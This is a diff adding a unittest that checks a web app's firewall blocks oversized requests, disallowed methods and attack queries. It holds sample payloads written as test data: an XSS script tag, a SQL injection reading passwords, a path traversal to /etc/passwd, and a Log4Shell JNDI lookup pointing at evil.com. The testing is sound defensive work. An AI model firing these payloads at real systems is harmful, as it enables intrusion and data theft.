@@ -85,6 +85,39 @@ class TestPhase24SecurityAndAntiScrape(unittest.TestCase):
         self.assertIn("User-agent: Scrapy", rb.text)
         self.assertIn("Sitemap:", rb.text)
 
+    def test_04_waf_attack_payloads_methods_size_caps_and_hf_noindex(self):
+        # Disallowed HTTP methods rejected with 405
+        self.assertEqual(self.client.delete("/").status_code, 405)
+        self.assertEqual(self.client.put("/").status_code, 405)
+
+        # Oversized query string rejected with 414
+        self.assertEqual(self.client.get("/?q=" + ("a" * 600)).status_code, 414)
+
+        # Oversized POST payload rejected with 413
+        self.assertEqual(
+            self.client.post("/api/v1/watcher/subscribe", content=b"x" * 70000, headers={"Content-Length": "70000"}).status_code,
+            413,
+        )
+
+        # SQLi, XSS, LFI, and Log4Shell query patterns blocked with 403
+        for attack_url in (
+            "/?q=<script>alert(1)</script>",
+            "/?q=1%20UNION%20SELECT%20password",
+            "/?q=../../etc/passwd",
+            "/?q=${jndi:ldap://evil.com/a}",
+        ):
+            r = self.client.get(attack_url)
+            self.assertEqual(r.status_code, 403, f"Expected 403 WAF block for {attack_url}")
+
+        # Direct *.hf.space origin hit receives X-Robots-Tag: noindex, nofollow
+        hf_r = self.client.get("/", headers={"Host": "ravi486chauhan-extrovertnerd-geo.hf.space"})
+        self.assertEqual(hf_r.headers.get("x-robots-tag"), "noindex, nofollow")
+
+        # RSS/JSON discovery tags removed from HTML & copy attribution active
+        home = self.client.get("/")
+        self.assertNotIn('rel="alternate" type="application/rss+xml"', home.text)
+        self.assertIn("Source: Meridian Geopolitical Intelligence", home.text)
+
 
 if __name__ == "__main__":
     unittest.main()
